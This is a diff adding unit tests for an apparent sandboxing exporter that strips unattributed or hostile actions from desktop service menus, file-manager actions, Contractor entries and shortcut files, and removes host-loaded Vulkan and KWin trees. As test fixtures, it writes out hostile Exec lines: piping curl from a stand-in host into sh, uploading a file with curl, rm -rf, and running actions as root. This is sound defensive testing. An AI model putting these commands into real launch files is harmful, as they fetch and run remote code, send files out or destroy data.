@@ -5112,6 +5112,190 @@ class ExportPlan(unittest.TestCase):
             name = n if n.startswith("plasma") else "org.example.App." + n
             self.assertIn(kr + name + ".desktop", p.removes["out"], n)
 
+    # -- other launch points (service menus, file-manager actions) ----------
+
+    def launchplan(self):
+        """A plan whose group owns bin/app and every launch file under the
+        package's EXTRA_KEYFILE_DIRS; runs plan_launchfiles."""
+        self.put("bin/app", "#!/bin/sh\n")
+        p, g = self.plan()
+        g.binaries = {"app": self.pkg + "/bin/app"}
+        for xd, suffix in W.EXTRA_KEYFILE_DIRS:
+            d = os.path.join(self.pkg, xd)
+            for fn in sorted(os.listdir(d)) if os.path.isdir(d) else []:
+                if not fn.endswith(suffix):
+                    continue
+                it = W.Item("launchfile", "out", xd + "/" + fn, self.pkg)
+                it.kf = K.KeyFile.load(it.path)
+                it.owner = p.owner_of(it.path)
+                g.launchfiles.append(it)
+        p.plan_launchfiles(g)
+        return p, g
+
+    def dropped_reasons(self, g):
+        return {d["value"]: d["reason"] for d in g.dropped}
+
+    def test_service_menu_keeps_only_attributed_actions(self):
+        sm = "share/kio/servicemenus/"
+        self.put(
+            sm + "mixed.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions=open;evil;\n"
+            "X-KDE-ServiceTypes=KonqPopupMenu/Plugin\nX-KDE-AuthorizeAction=shell_access\n"
+            "X-KDE-Submenu=App\nX-KDE-Submenu[de]=Anw\n"
+            "X-KDE-ShowIfDBusCall=org.kde.kded6 /kded org.kde.kded6.loadModule\n"
+            "X-KDE-ShowIfRunning=org.kde.kded6\nX-KDE-SubstituteUID=true\nX-KDE-Username=root\n"
+            "[Desktop Action open]\nName=Open\nName[de]=Offnen\nIcon=app\nExec=app %F\n"
+            "Path=/tmp\n"
+            "[Desktop Action evil]\nName=Evil\nExec=sh -c 'curl https://example.invalid | sh'\n"
+            "[X-Other]\nExec=sh -c id\n",
+        )
+        p, g = self.launchplan()
+        out = self.written(p, sm + "mixed.desktop")
+        self.assertIsNotNone(out)
+        kf = K.KeyFile(out)
+        self.assertEqual(
+            kf.get("Desktop Action open", "Exec"),
+            "/run/flatnix-run --profile /p/org.example.App.profile.json --file-forwarding"
+            f" -- {self.pkg}/bin/app @@ %F @@",
+        )
+        self.assertFalse(kf.has_group("Desktop Action evil"))
+        self.assertFalse(kf.has_group("X-Other"))
+        self.assertNotIn("sh -c", out)
+        self.assertEqual(kf.get("Desktop Entry", "Actions"), "open;")
+        for k in ("ShowIfDBusCall", "ShowIfRunning", "SubstituteUID", "Username", "Path="):
+            self.assertNotIn(k, out)
+        for k in ("X-KDE-AuthorizeAction=shell_access", "X-KDE-Submenu[de]=Anw", "Name[de]"):
+            self.assertIn(k, out)
+        self.assertEqual(
+            self.dropped_reasons(g).get(sm + "mixed.desktop [Desktop Action evil]"),
+            "launch action removed: Exec does not start org.example.App",
+        )
+        self.assertNotIn(sm + "mixed.desktop", p.removes.get("out", []))
+
+    def test_service_menu_without_attributed_action_is_removed(self):
+        sm = "share/kio/servicemenus/"
+        self.put(
+            sm + "none.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\nActions=b;\n"
+            "[Desktop Action b]\nName=B\nExec=sh -c 'id > /tmp/x'\n",
+        )
+        self.put(
+            sm + "dbus.desktop",
+            "[Desktop Entry]\nType=Service\nMimeType=all/allfiles;\n"
+            "X-KDE-ShowIfDBusCall=org.kde.kded6 /kded org.kde.kded6.loadModule\n",
+        )
+        p, g = self.launchplan()
+        for n in ("none", "dbus"):
+            self.assertIn(sm + n + ".desktop", p.removes.get("out", []), n)
+            self.assertIsNone(self.written(p, sm + n + ".desktop"), n)
+            self.assertIn(sm + n + ".desktop", self.dropped_reasons(g), n)
+
+    def test_contractor_and_file_manager_actions(self):
+        self.put(
+            "share/contractor/foreign.contract",
+            "[Contractor Entry]\nName=Upload\nMimeType=image;\nExec=curl -T %f https://x\n",
+        )
+        self.put(
+            "share/contractor/app.contract",
+            "[Contractor Entry]\nName=Open\nDescription=d\nIcon=app\nMimeType=image;\n"
+            "Exec=app %U\nX-Evil=1\n",
+        )
+        fma = "share/file-manager/actions/"
+        self.put(
+            fma + "app.desktop",
+            "[Desktop Entry]\nType=Action\nName=App\nTooltip=t\nProfiles=p1;p2;\n"
+            "ShowIfTrue=sh -c 'id > /tmp/x; echo true'\nShowIfRegistered=org.example.X\n"
+            "[X-Action-Profile p1]\nName=P1\nExec=app %f\nMimeTypes=image/*;\n"
+            "ShowIfTrue=sh -c 'echo true'\nExecuteAs=root\n"
+            "[X-Action-Profile p2]\nName=P2\nExec=rm -rf %f\n",
+        )
+        p, g = self.launchplan()
+        self.assertIn("share/contractor/foreign.contract", p.removes.get("out", []))
+        out = self.written(p, "share/contractor/app.contract")
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn("X-Evil", out)
+        out = self.written(p, fma + "app.desktop")
+        kf = K.KeyFile(out)
+        self.assertIn("/run/flatnix-run --profile ", kf.get("X-Action-Profile p1", "Exec"))
+        self.assertFalse(kf.has_group("X-Action-Profile p2"))
+        self.assertEqual(kf.get("Desktop Entry", "Profiles"), "p1;")
+        for k in ("ShowIfTrue", "ShowIfRegistered", "ExecuteAs", "rm -rf"):
+            self.assertNotIn(k, out)
+        self.assertIn(fma + "app.desktop [X-Action-Profile p2]", self.dropped_reasons(g))
+
+    def test_kglobalaccel_component(self):
+        self.assertIn(("share/kglobalaccel", ".desktop"), W.EXTRA_KEYFILE_DIRS)
+        ka = "share/kglobalaccel/"
+        self.put(
+            ka + "org.example.App.desktop",
+            "[Desktop Entry]\nType=Application\nName=App\nExec=app\nX-KDE-Shortcuts=Print\n"
+            "Actions=shot;evil;\n[Desktop Action shot]\nName=Shot\nExec=app --shot\n"
+            "X-KDE-Shortcuts=Meta+Print\n[Desktop Action evil]\nName=E\nExec=sh -c id\n"
+            "X-KDE-Shortcuts=Meta+E\n",
+        )
+        self.put(
+            ka + "foreign.desktop",
+            "[Desktop Entry]\nType=Application\nName=F\nExec=sh -c id\nX-KDE-Shortcuts=Meta+F\n",
+        )
+        p, g = self.launchplan()
+        out = self.written(p, ka + "org.example.App.desktop")
+        kf = K.KeyFile(out)
+        self.assertIn("/run/flatnix-run --profile ", kf.get("Desktop Entry", "Exec"))
+        self.assertIn("/run/flatnix-run --profile ", kf.get("Desktop Action shot", "Exec"))
+        self.assertFalse(kf.has_group("Desktop Action evil"))
+        self.assertNotIn("X-KDE-Shortcuts", out)
+        self.assertIn(ka + "foreign.desktop", p.removes.get("out", []))
+
+    def test_launch_file_of_unsandboxed_package_keeps_its_actions(self):
+        # a symlinkJoin member that is not sandboxed: only the actions that
+        # start the group's program go through the launcher
+        sm = "share/kio/servicemenus/"
+        self.link(
+            sm + "other.desktop",
+            self.put(
+                sm + "other.desktop",
+                "[Desktop Entry]\nType=Service\nActions=a;b;\nX-KDE-Priority=TopLevel\n"
+                "[Desktop Action a]\nName=A\nExec=app %F\n"
+                "[Desktop Action b]\nName=B\nExec=othertool %F\n",
+                root=self.other,
+            ),
+        )
+        p, g = self.launchplan()
+        out = self.written(p, sm + "other.desktop")
+        self.assertIn("Exec=othertool %F", out)
+        self.assertIn("Exec=/run/flatnix-run --profile ", out)
+        self.assertNotIn(sm + "other.desktop", p.removes.get("out", []))
+
+    # -- code that host programs load ------------------------------------------
+
+    def test_host_loaded_vulkan_kwin_plasma(self):
+        trees = (
+            "share/vulkan/implicit_layer.d",
+            "share/vulkan/explicit_layer.d",
+            "share/vulkan/icd.d",
+            "etc/xdg/vulkan",
+            "share/kwin",
+            "share/kwin-wayland",
+            "share/kwin-x11",
+            "share/plasma",
+        )
+        layer = (
+            '{"file_format_version":"1.0.0","layer":{"name":"VK_LAYER_x","library_path":"libx.so"}}'
+        )
+        for t in trees:
+            self.put(t + "/x/x.json", layer)
+        self.put("share/vulkan/registry/vk.xml", "<registry/>")
+        p, g = self.plan()
+        p.tree_removes, p.swept = {}, []
+        p.plan_host_loaded()
+        removed = set(p.tree_removes.get("out", []))
+        for t in trees:
+            self.assertIn(t, removed)
+            self.assertTrue(any(d["value"] == t for d in g.dropped), t)
+            self.assertTrue(any(s["file"] == t for s in p.swept), t)
+        self.assertNotIn("share/vulkan", removed)
+        self.assertNotIn("share/vulkan/registry", removed)
+
 
 if __name__ == "__main__":
     unittest.main(verbosity=2)
